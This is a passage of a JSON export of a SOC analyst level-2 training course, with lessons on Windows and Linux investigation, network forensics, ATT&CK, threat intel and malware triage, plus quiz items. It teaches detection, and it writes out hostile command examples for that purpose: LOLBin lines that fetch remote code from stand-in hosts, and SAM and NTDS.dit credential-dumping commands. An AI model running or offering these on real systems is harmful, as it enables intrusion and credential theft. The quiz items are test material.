@@ -1,0 +1,4072 @@
+{
+  "generatedAt": "2026-11-04T07:54:32.736Z",
+  "exporter": "scripts/export/extract-courses.ts",
+  "course": {
+    "sourceId": "SOC-201/track",
+    "code": "SOC-201",
+    "name": "SOC Analyst Level 2 — Investigation & Response",
+    "tier": "L2",
+    "blurb": "The investigation bench: deep Windows and Linux artifact analysis, network traffic forensics, MITRE ATT&CK fluency, operational threat intelligence, malware triage, identity attacks, cloud monitoring, vulnerability management, and running containment end to end.",
+    "examId": "medium",
+    "stats": {
+      "modules": 4,
+      "lessons": 11,
+      "minutes": 100,
+      "sections": 59,
+      "sectionChars": 29673,
+      "tips": 22,
+      "codeBlocks": 1,
+      "tables": 3,
+      "bullets": 21,
+      "knowledgeCheckQuestions": 22,
+      "rewindQuestions": 12,
+      "examQuestions": 100
+    }
+  },
+  "completionRequirements": {
+    "lessonsRead": "every lesson marked read in the reader",
+    "knowledgeChecks": "every lesson knowledge check passed at ≥70% (server-graded)",
+    "rewindQuizzes": "every module rewind quiz passed at ≥70% (server-graded)",
+    "capstone": "SOC-201 capstone exercise completed in the Training Lab",
+    "certification": "pass the linked medium certification exam at ≥70%"
+  },
+  "modules": [
+    {
+      "sourceId": "SOC-201/module/l2-m1",
+      "idx": 1,
+      "id": "l2-m1",
+      "title": "Endpoint & Network Investigation",
+      "blurb": "Sysmon, registry and LOLBins on Windows, Linux/macOS evidence, and full packet / Zeek network analysis — the investigator’s core sources.",
+      "labTitle": "Investigate a malware execution with no step guidance",
+      "lab": {
+        "sourceId": "SOC-201/module/l2-m1/lab/L2-independent-malware-intermediate-standard",
+        "level": "L2",
+        "levelTitle": "Incident Investigator — Correlation & Scoping",
+        "mode": "independent",
+        "modeName": "Independent Investigation",
+        "modeBlurb": "No step instructions. You choose which evidence to inspect, document findings and submit a conclusion.",
+        "difficulty": "intermediate",
+        "difficultyName": "Intermediate",
+        "difficultyBlurb": "Multiple related events, limited ambiguity.",
+        "length": "standard",
+        "lengthName": "Standard Investigation",
+        "lengthMinutes": "15–30 min",
+        "categories": [
+          {
+            "id": "malware",
+            "name": "Malware & Endpoint Detection",
+            "blurb": "Droppers, injected processes, canary-file ransomware — EDR behavioral detections."
+          }
+        ]
+      },
+      "lessonIds": [
+        "l2-01",
+        "l2-02",
+        "l2-03"
+      ],
+      "lessons": [
+        {
+          "sourceId": "SOC-201/lesson/l2-01",
+          "id": "l2-01",
+          "title": "Windows investigation deep-dive: Sysmon, registry, LOLBins",
+          "mins": 10,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-01/section/1",
+              "n": 1,
+              "h": "Sysmon: the event log that pays the bills",
+              "md": "**Sysmon** (System Monitor) is the free Microsoft driver that turns Windows into a telemetry firehose. The event IDs an L2 must read without hesitation:\n| ID | Event | Pivot it answers |\n| --- | --- | --- |\n| 1 | Process creation (+command line, parent, hash) | Who launched what, from where |\n| 3 | Network connection | Which process talked to which IP |\n| 8 | CreateRemoteThread | Code injection |\n| 10 | ProcessAccess | Credential theft (LSASS access!) |\n| 11 | File creation | Where the payload landed |\n| 13 | Registry value set | Run-key persistence |\n| 22 | DNS query | C2/DGA domains per process |\n| 25 | Process tampering | Process hollowing hints |",
+              "stats": {
+                "chars": 658,
+                "codeBlocks": 0,
+                "tables": 1,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-01/section/2",
+              "n": 2,
+              "h": "The process tree tells the infection story",
+              "md": "Read a compromise bottom-up by parentage: `outlook.exe → winword.exe → cmd.exe → powershell.exe -enc <base64> → dropper.exe` narrates *phishing → macro → encoded PowerShell → payload* in one glance. Attackers use **process injection** (event 8) and **hollowing** (event 25) precisely to break this story — a legit-signed `svchost.exe` with a bizarre command line or no service context is the tell. When the tree is broken, pivot on **hash + network + timeline** instead.",
+              "stats": {
+                "chars": 470,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-01/section/3",
+              "n": 3,
+              "h": "LOLBins: abuse of the signed and trusted",
+              "md": "Living-off-the-land binaries execute attacker intent **without dropping new files**. The classics and their tells:\n- `certutil.exe -urlcache -f http://x/p.exe` — a certificate tool downloading files\n- `mshta.exe http://x/evil.hta` — HTML app engine executing remote script\n- `rundll32.exe javascript:...` — running script via a DLL loader\n- `regsvr32.exe /i:http://x.sct` — \"squiblydoo\"\n- `bitsadmin.exe /transfer` — download via the update service\nDetection signature in one line: **system binaries performing network operations** (pair Sysmon 1 with Sysmon 3 by process GUID).",
+              "stats": {
+                "chars": 578,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 5,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-01/section/4",
+              "n": 4,
+              "h": "Registry: persistence and forensics gold",
+              "md": "Persistence keys to check on every compromised host: the **Run/RunOnce** keys (HKCU and HKLM `...\\CurrentVersion\\Run`), services (`...\\CurrentVersion\\Services`), Winlogon shell/userinit, image hijacks (`Image File Execution Options` debugger entries), and scheduled task registry traces. Forensic value beyond persistence: **ShimCache/AmCache** (program execution history), **MRU lists**, and typed paths record user activity long after logs roll.",
+              "stats": {
+                "chars": 447,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-01/section/5",
+              "n": 5,
+              "h": "Credential theft signatures",
+              "md": "The moment an attacker touches **LSASS** the incident changes severity: Sysmon **EID 10** with `TargetImage: lsass.exe` from anything other than AV/EDR (and ` grantedAccess 0x1010` patterns) is the mimikatz-family signature — dump credentials → pass-the-hash → lateral movement is minutes away. Similar weight: `reg save HKLM\\SAM/SYSTEM`, `ntdsutil` snapshots of NTDS.dit, and `vssadmin` shadow-copy abuse on a DC. Any of these on a domain controller = all-hands incident.",
+              "stats": {
+                "chars": 472,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-01/section/6",
+              "n": 6,
+              "h": "Scheduled tasks, services and WMI persistence",
+              "md": "Three persistence mechanisms beyond registry: **scheduled tasks** (event 4698, or schtasks at creation; watch for tasks running from `\\Temp`), **new services** (event 7045 with a binary path in a user-writable directory), and **WMI event subscriptions** (the stealthiest — filter + consumer in `root\\subscription`, no new files). L2 closeout of any endpoint compromise includes sweeping all three across the fleet, not just the patient zero.",
+              "stats": {
+                "chars": 441,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-01/tip/1",
+              "n": 1,
+              "text": "Sysmon Event 10 targeting lsass.exe from a non-EDR process is a severity-changing finding — treat it as confirmed credential theft and escalate immediately."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-01/tip/2",
+              "n": 2,
+              "text": "Pair Sysmon 1 with Sysmon 3 by process GUID: \"system binary making network connections\" catches most LOLBin abuse in one query."
+            }
+          ]
+        },
+        {
+          "sourceId": "SOC-201/lesson/l2-02",
+          "id": "l2-02",
+          "title": "Linux and macOS investigation",
+          "mins": 9,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-02/section/1",
+              "n": 1,
+              "h": "Linux compromise triage: the ordered sweep",
+              "md": "A disciplined host sweep in order: (1) `ps auxf` — process tree, look for shells under daemons; (2) network: `ss -tulpn`, `lsof -i -P` — listeners and egress that should not exist; (3) persistence: `crontab -l` for every user, `/etc/cron*`, `systemctl list-timers`, user systemd units, `~/.ssh/authorized_keys`; (4) file drops: `/tmp`, `/dev/shm`, `/var/tmp`, recently modified binaries (`find / -mtime -2 -type f -executable`); (5) integrity: immutable bits (`lsattr`), replaced binaries (debsums/rpm -Va); (6) accounts: new users, UID 0 duplicates, sudoers changes.",
+              "stats": {
+                "chars": 567,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-02/section/2",
+              "n": 2,
+              "h": "Reading the logs like a detective",
+              "md": "`/var/log/auth.log` gives the authentication story: brute-force patterns, successful logins from strange IPs (`Accepted publickey`/`password`), and `sudo` escalation. `/var/log/syslog` timestamps correlate system events. Web compromise lives in access logs — look for **odd URI patterns** (long encoded paths, `/uploads/shell.php`, `POST` spikes to one script), suspicious **user-agents** (`sqlmap`, `python-requests`, `curl/`), and error 500s following successful uploads. `journalctl --since` + `-u <unit>` reconstructs service-level timelines.",
+              "stats": {
+                "chars": 546,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-02/section/3",
+              "n": 3,
+              "h": "Webshells",
+              "md": "A webshell is attacker code executing on your web tier. Signatures: new files under web roots (`find /var/www -mtime -7`), PHP files containing `eval(base64_decode`/`system(`/`passthru`, unexpected outbound connections from `www-data` or `apache` processes (the smoking gun — web servers are not SSH clients), and access-log lines showing **parameterized GET/POST to a static-looking file**. Response: isolate, snapshot for forensics, identify entry vector (unpatched CVE? upload bypass? stolen FTP creds?), then sweep every other web root for the same signature.",
+              "stats": {
+                "chars": 563,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-02/section/4",
+              "n": 4,
+              "h": "macOS specifics",
+              "md": "macOS attacks increasingly mirror enterprise Windows patterns. Telemetry: **Unified Log** (`log show`), audit (OpenBSM), and EDR. Persistence locations: **LaunchAgents/LaunchDaemons** (`~/Library/LaunchAgents`, `/Library/Launch*`), login items, shell profiles. Abuse of legit tools: `osascript` (AppleScript execution), `curl` download chains, `dnscrypt`, and signed-but-abused binaries. Identity risk concentrates in **Entra ID/Okta** sessions — the macOS endpoint often matters as the *origin of a stolen session cookie* (infostealers love Safari/Chrome cookies).",
+              "stats": {
+                "chars": 565,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-02/section/5",
+              "n": 5,
+              "h": "Anti-forensics and what it looks like",
+              "md": "Attackers tamper: `rm` on logs (check file existence vs journal), `touch -t` timestamp forging (compare file mtime vs journal/inode metadata), history file truncation (`HISTSIZE=0` in env or empty `.bash_history` with recent `w` activity), hidden files/directories (`/tmp/. `, names with leading dots), and **timestomping** of binaries. Anti-forensics is itself evidence — a truncated history is a confession; preserve volatile data (`ps`, `ss`, memory) before it degrades.",
+              "stats": {
+                "chars": 473,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-02/tip/1",
+              "n": 1,
+              "text": "The single highest-signal Linux check: outbound connections owned by web/service accounts. A web server process running an SSH client is never legitimate."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-02/tip/2",
+              "n": 2,
+              "text": "Preserve volatile evidence first (ps, ss, memory) — Linux logs and process state do not survive reboots or log rotation."
+            }
+          ]
+        },
+        {
+          "sourceId": "SOC-201/lesson/l2-03",
+          "id": "l2-03",
+          "title": "Network traffic analysis: pcap, Wireshark and Zeek",
+          "mins": 10,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-03/section/1",
+              "n": 1,
+              "h": "Why packet-level evidence beats logs alone",
+              "md": "Logs tell you what a *sensor* thought happened; a **pcap** tells you what actually crossed the wire. L2 pulls pcaps when: logs disagree with each other, malware behavior needs confirming (what did that beacon actually send?), data exfiltration needs quantifying (bytes out, exactly), or an intruder may have planted fake log events. Full packet capture is expensive — most shops capture selectively (DMZ, egress, DMZ-to-core) and retain days, so request captures **early** before they roll off.",
+              "stats": {
+                "chars": 494,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-03/section/2",
+              "n": 2,
+              "h": "Wireshark: the five filters that do 90% of the work",
+              "md": "```\nip.addr == 203.0.113.7            # everything to/from a host\nhttp.request                       # all web requests\ndns                                # DNS story\ntcp.flags.syn == 1 && tcp.flags.ack == 0   # connection attempts (scans)\ntcp.stream eq 42                   # follow one conversation\n```\nMethod for any investigation: filter the suspect host → sort by time → **Follow TCP stream** on the interesting conversation → read the request/response exchange like a transcript. Export objects (File → Export Objects → HTTP) to recover payloads without leaving Wireshark.",
+              "stats": {
+                "chars": 578,
+                "codeBlocks": 1,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-03/section/3",
+              "n": 3,
+              "h": "TLS-encrypted traffic: read the metadata",
+              "md": "You can still see: the **SNI** (destination hostname), **JA3 client / JA3S server** fingerprints (identify the TLS client library — malware differs from browsers), certificate details (self-signed? wildcard? fresh?), connection timing and volume. A \"browser\" process presenting a Python-requests JA3 is a lie; a fresh domain with a Let's Encrypt cert and non-browser JA3 is your C2. **JA3/JA4** matching against threat intel feeds is the modern pivot.",
+              "stats": {
+                "chars": 451,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-03/section/4",
+              "n": 4,
+              "h": "Zeek: network metadata at scale",
+              "md": "**Zeek** (formerly Bro) generates structured logs from traffic: `conn.log` (every connection: who, where, bytes, duration), `dns.log`, `http.log`, `ssl.log` (incl. JA3), `files.log` (file transfers carved from traffic, with hashes!), and `weird.log`. Zeek turns a pcap problem into a *query* problem: \"all SSL connections to domains registered < 30 days ago\" or \"conn.log pairs with near-identical byte counts every 60s\" — the beaconing hunt in one join.",
+              "stats": {
+                "chars": 454,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-03/section/5",
+              "n": 5,
+              "h": "Beaconing math: proving C2 with data",
+              "md": "Beacon detection = **interval regularity + low jitter + long dwell**. In `conn.log`, group by (src, dst, dst_port); compute the **standard deviation of inter-connection deltas** relative to the mean (coefficient of variation). Human traffic is bursty (high CV); machine callbacks are metronomic (low CV). Add corroborators before declaring: destination domain age, JA3 match, bytes-per-session pattern, and the process on the endpoint (EDR join). One regular beacon is suggestive; three independent corroborators is a finding.",
+              "stats": {
+                "chars": 526,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-03/section/6",
+              "n": 6,
+              "h": "Tunneling and exfil patterns",
+              "md": "- **DNS tunneling**: many TXT queries to one domain, high-entropy subdomains, unusual query lengths (>50 chars)\n- **ICMP tunneling**: oversized, constant-size ICMP payloads\n- **Domain fronting**: SNI of a legit CDN, Host header of the C2\n- **Slow-drip exfil**: small persistent outbound transfers to cloud storage (fronting on archive/backup endpoints)\n- **QUIC abuse**: everything above on UDP/443, invisible to TCP-only appliances\nThe quantitative question for each: bytes out over time, versus that host's own baseline.",
+              "stats": {
+                "chars": 522,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 5,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-03/tip/1",
+              "n": 1,
+              "text": "Request pcaps early — capture retention is usually days, and the moment you need it most is the moment it is already rolling off."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-03/tip/2",
+              "n": 2,
+              "text": "CV (stddev/mean) of connection intervals under ~0.2 with dozens of samples = machine-timed. Then corroborate with domain age and JA3 before declaring C2."
+            }
+          ]
+        }
+      ],
+      "rewind": {
+        "sourceId": "SOC-201/quiz/rewind:l2-m1",
+        "id": "rewind:l2-m1",
+        "questions": [
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m1/q1",
+            "n": 1,
+            "q": "Sysmon Event 13 shows a new value written to HKCU\\...\\CurrentVersion\\Run by an unsigned process. What does this most indicate?",
+            "options": [
+              "A DNS query resolving an unknown domain",
+              "Code injection into a remote process",
+              "Run-key persistence that re-executes at logon",
+              "Process hollowing of a system binary"
+            ],
+            "hint": "The Sysmon table maps each event ID to the question it answers."
+          },
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m1/q2",
+            "n": 2,
+            "q": "You need hashes of files a suspect host downloaded over HTTP, without touching the pcap again. Which Zeek log?",
+            "options": [
+              "files.log — transfers carved from traffic, with hashes",
+              "conn.log — connection bytes and duration only",
+              "dns.log — query names and responses",
+              "weird.log — protocol anomaly notices"
+            ],
+            "hint": "The Zeek section lists which log carves files straight from traffic."
+          },
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m1/q3",
+            "n": 3,
+            "q": "A dropped binary's mtime predates the OS installation. Which check resolves the discrepancy?",
+            "options": [
+              "Compare against antivirus quarantine timestamps",
+              "Re-image the drive and re-read the metadata",
+              "Trust the mtime — filesystems rarely lie",
+              "Compare file mtime against journal and inode metadata"
+            ],
+            "hint": "The anti-forensics section covers timestamp forging and its cross-check."
+          }
+        ]
+      }
+    },
+    {
+      "sourceId": "SOC-201/module/l2-m2",
+      "idx": 2,
+      "id": "l2-m2",
+      "title": "ATT&CK, Threat Intel & Malware Analysis",
+      "blurb": "Map behavior to MITRE ATT&CK, run intelligence-driven investigations, and triage malware families from detonation evidence.",
+      "labTitle": "Correlate C2 traffic with intelligence in an open investigation",
+      "lab": {
+        "sourceId": "SOC-201/module/l2-m2/lab/L2-independent-dns-network-intermediate-standard",
+        "level": "L2",
+        "levelTitle": "Incident Investigator — Correlation & Scoping",
+        "mode": "independent",
+        "modeName": "Independent Investigation",
+        "modeBlurb": "No step instructions. You choose which evidence to inspect, document findings and submit a conclusion.",
+        "difficulty": "intermediate",
+        "difficultyName": "Intermediate",
+        "difficultyBlurb": "Multiple related events, limited ambiguity.",
+        "length": "standard",
+        "lengthName": "Standard Investigation",
+        "lengthMinutes": "15–30 min",
+        "categories": [
+          {
+            "id": "dns-network",
+            "name": "Suspicious DNS & Network",
+            "blurb": "DNS tunneling, port sweeps, volumetric floods — and the authorized scanners among them."
+          }
+        ]
+      },
+      "lessonIds": [
+        "l2-04",
+        "l2-05",
+        "l2-06"
+      ],
+      "lessons": [
+        {
+          "sourceId": "SOC-201/lesson/l2-04",
+          "id": "l2-04",
+          "title": "MITRE ATT&CK in depth",
+          "mins": 9,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-04/section/1",
+              "n": 1,
+              "h": "The structure: tactics, techniques, procedures",
+              "md": "**ATT&CK** is a knowledge base of adversary behavior organized as: **Tactics** (the *why* — the attacker's goal at a stage: Initial Access, Execution, Persistence, Privilege Escalation, Defense Evasion, Credential Access, Discovery, Lateral Movement, Collection, Command & Control, Exfiltration, Impact) → **Techniques** (the *how* — T1566 Phishing, T1059 Command & Scripting Interpreter) → **Sub-techniques** (T1566.002 Spearphishing Link). **Procedures** are the specific implementations by real actors. Enterprise matrices cover Windows/Linux/macOS/Cloud/Network/IaaS/Containers.",
+              "stats": {
+                "chars": 582,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-04/section/2",
+              "n": 2,
+              "h": "From alert to technique: the mapping discipline",
+              "md": "Map **observed behavior**, not malware names. A \"PowerShell downloading a script\" is not one technique — the download is **T1105 Ingress Tool Transfer**, the execution is **T1059.001 PowerShell**, the encoding is **T1027 Obfuscation**. The mapping questions: what did the attacker *want* (tactic), what *mechanism* did they use (technique), what *evidence* proves it (your artifacts)? A technique mapping without an evidence reference is an opinion; with one, it is intelligence.",
+              "stats": {
+                "chars": 479,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-04/section/3",
+              "n": 3,
+              "h": "Using ATT&CK as an investigation checklist",
+              "md": "When scoping a compromise, walk the tactics as questions: How did they get in (Initial Access)? What ran (Execution)? How do they stay (Persistence — check Run keys, tasks, services, WMI)? How do they hide (Defense Evasion — log clearing, LOLBins)? What did they take (Credential Access — LSASS, Kerberoasting)? Where did they go (Lateral Movement — 4624 type 3, SMB, WinRM)? The matrix converts \"I don't know what else to check\" into a systematic sweep.",
+              "stats": {
+                "chars": 454,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-04/section/4",
+              "n": 4,
+              "h": "Detection coverage and gap analysis",
+              "md": "Mature SOCs map every detection rule to its technique IDs, producing a **coverage heatmap**. Gaps — unmonitored techniques relevant to your threat model — drive detection-engineering priorities. As L2 you feed this loop: every incident post-mortem should answer \"which techniques did the attacker use, which did we detect, which did we miss?\" That answer becomes next quarter's detection backlog.",
+              "stats": {
+                "chars": 396,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-04/section/5",
+              "n": 5,
+              "h": "ATT&CK in communications",
+              "md": "ATT&CK IDs are a shared professional language: \"`T1021.001 RDP` lateral movement from WS-FIN-04 to DC-01\" is instantly precise to any SOC, vendor, or auditor. Use IDs *plus* plain-language names (never IDs alone — say the technique too). For leadership, translate tactics into business phases: \"they have credentials (Credential Access) and are moving toward the servers (Lateral Movement)\" — the tactic names are already nearly plain English.",
+              "stats": {
+                "chars": 443,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-04/tip/1",
+              "n": 1,
+              "text": "Map behavior, not malware brand names. \"Emotet\" tells you nothing durable; \"T1566.001 + T1059.001 + T1105\" describes a repeatable pattern you can detect."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-04/tip/2",
+              "n": 2,
+              "text": "In every post-incident review, list which ATT&CK techniques were used, detected, and missed. That list is your detection backlog."
+            }
+          ]
+        },
+        {
+          "sourceId": "SOC-201/lesson/l2-05",
+          "id": "l2-05",
+          "title": "Threat intelligence operations",
+          "mins": 9,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-05/section/1",
+              "n": 1,
+              "h": "The intelligence pyramid: strategic to tactical",
+              "md": "**Strategic intel** — who attacks our industry, why, with what appetite (feeds executive risk decisions). **Operational intel** — campaigns, TTPs, actor profiles (feeds detection engineering and hunt priorities). **Tactical intel** — the atomic observables: hashes, IPs, domains, URLs (feeds block lists and alert enrichment). L2 mostly consumes tactical + operational. The failure mode to avoid: drowning in tactical IOCs that decay in days while ignoring TTPs that never expire.",
+              "stats": {
+                "chars": 480,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-05/section/2",
+              "n": 2,
+              "h": "The Pyramid of Pain",
+              "md": "Bianco's pyramid ranks indicators by how much they *hurt* the attacker when you block them:\n| Indicator | Attacker pain | Why |\n| --- | --- | --- |\n| Hash | Trivial | Recompile = new hash |\n| IP | Easy | Cheap to rotate |\n| Domain | Simple | Small cost |\n| Network/host artifacts | Annoying | Must retool |\n| Tools | Challeng | Must rewrite |\n| **TTPs** | **Hurts** | Must retrain and rethink |\nChasing IPs/hashes blocks yesterday's attack. Matching TTPs (behavior patterns) catches tomorrow's. Every escalation you write should climb the pyramid one level above raw IPs.",
+              "stats": {
+                "chars": 571,
+                "codeBlocks": 0,
+                "tables": 1,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-05/section/3",
+              "n": 3,
+              "h": "IOC lifecycle and confidence",
+              "md": "An IOC is born (observed in an incident or feed), **enriched** (context: malware family, campaign, first/last seen), **scored** (confidence: single-source low → multi-source corroborated high), **applied** (block lists, detections, hunts), then **decays** (attackers rotate infrastructure; stale IPs get reassigned to innocent customers). Retiring IOCs on schedule matters as much as adding them — a firehose without decay becomes a false-positive machine. Record source and timestamp with every indicator in your tickets.",
+              "stats": {
+                "chars": 522,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-05/section/4",
+              "n": 4,
+              "h": "Attribution: read it with professional skepticism",
+              "md": "Vendor reports say \"APT-41 or a proxy thereof did X\". Attribution chains (infrastructure overlap → tooling overlap → tradecraft) are probabilistic and political. As an operator: **copy the TTPs, cite the attribution**. Your job is response, not geopolitics — but the *campaign* context (\"this actor exfiltrates for espionage, does not deploy ransomware\") does change your containment posture, so consume campaign reporting seriously while holding names loosely.",
+              "stats": {
+                "chars": 461,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-05/section/5",
+              "n": 5,
+              "h": "Feeding and consuming intel in a SOC",
+              "md": "Inputs: commercial feeds, ISAC/sector sharing, open sources (abuse.ch, OTX), vendor reports, and **your own incidents** (the highest-fidelity source you will ever have). Outputs your SOC should produce: IOC packages for blocking, TTP mappings for detection engineering, and incident summaries for the sector. Standards: **STIX/TAXII** for machine exchange, MISP for collaborative management. The operational test of intel: did it change a decision (block, hunt, patch) within its lifetime?",
+              "stats": {
+                "chars": 489,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-05/tip/1",
+              "n": 1,
+              "text": "Before blocking any feed-supplied IOC, check its age. IPs older than ~6 months without re-validation are often innocent reassignments — FP generators."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-05/tip/2",
+              "n": 2,
+              "text": "Every incident you close should produce at least one pyramid-climbing indicator: a network artifact, a tool signature, or a TTP-based detection idea."
+            }
+          ]
+        },
+        {
+          "sourceId": "SOC-201/lesson/l2-06",
+          "id": "l2-06",
+          "title": "Malware triage and families",
+          "mins": 9,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-06/section/1",
+              "n": 1,
+              "h": "Triage ≠ full RE: what L2 must extract",
+              "md": "L2 malware triage answers five questions, not \"reverse the binary\": (1) **What is it?** family/class via TI and sandbox; (2) **What does it do?** behaviors that matter — persistence, C2, credential access; (3) **Where did it come from?** dropper chain and entry vector; (4) **Where else is it?** sweep by hash, then by *behavior* (hashes mutate); (5) **What IOCs do we extract?** domains, IPs, mutexes, JA3, persistence locations. Full reverse-engineering is L3/malware-team work.",
+              "stats": {
+                "chars": 480,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-06/section/2",
+              "n": 2,
+              "h": "The delivery chain: droppers, loaders, payload",
+              "md": "Modern malware is staged: a **dropper** (small, often script or macro) fetches a **loader/stager** (packs/unpacks in memory) which runs the **payload** (stealer/RAT/ransomware). Each stage may live on disk only briefly — hence \"fileless\" attacks that keep everything in PowerShell/memory. Investigation consequence: the hash you caught is *one stage*; hunt the neighbors (what downloaded it? what did it download? what did it inject into?). A single-stage hunt is how patient zero's peers stay compromised.",
+              "stats": {
+                "chars": 506,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-06/section/3",
+              "n": 3,
+              "h": "Families you should recognize on sight",
+              "md": "- **Infostealers** (RedLine, Raccoon, Lumma): grab browser passwords/cookies; follow-up = session hijack logins\n- **RATs** (AsyncRAT, Quasar, Remcos): full remote control, keylogging\n- **Loaders** (Emotet-class, Qakbot heritage): distribute whatever pays\n- **Ransomware** (LockBit-class, BlackCat/ALPHV): encrypt + double-extort; exfil happens *before* encryption\n- **Wipers**: destruction, no ransom — nation-state flavored\nFamily identification guides response: a stealer means credential resets everywhere; a RAT means host rebuild + C2 blocking; ransomware means IR activation and executive escalation immediately.",
+              "stats": {
+                "chars": 618,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 5,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-06/section/4",
+              "n": 4,
+              "h": "Sandboxing and detonation discipline",
+              "md": "Detonate **only** in isolated VMs or commercial sandboxes (ANY.RUN, vendor detonation), never on corporate endpoints or \"a spare laptop\". Read the sandbox report in order: network (C2? exfil?), filesystem (drops? persistence?), registry, process tree, then **mutexes and JA3** — the best sweep pivots. Caveats: modern malware **detects sandboxes** (sleeps, checks for VM artifacts, geofences) — a boring detonation is not an all-clear, only one data point. Pair with static TI on the hash and strings.",
+              "stats": {
+                "chars": 501,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-06/section/5",
+              "n": 5,
+              "h": "Ransomware-specific playbook points",
+              "md": "The moment ransomware is suspected: (1) isolate — network containment on affected hosts *before* anything else (it spreads laterally via SMB in minutes); (2) check **backups immediately** (offline/immutable status determines the company's fate); (3) preserve evidence (ransom notes, encrypted samples, C2 IOCs); (4) engage IR leadership, legal, and executives — extortion is a business crisis, not just IT; (5) hunt for the *pre-encryption* intrusions: ransomware is the finale; the actor was usually inside for weeks (exfil, credential theft, initial access brokering). Never pay-rush: legal/comms own that decision, not the SOC.",
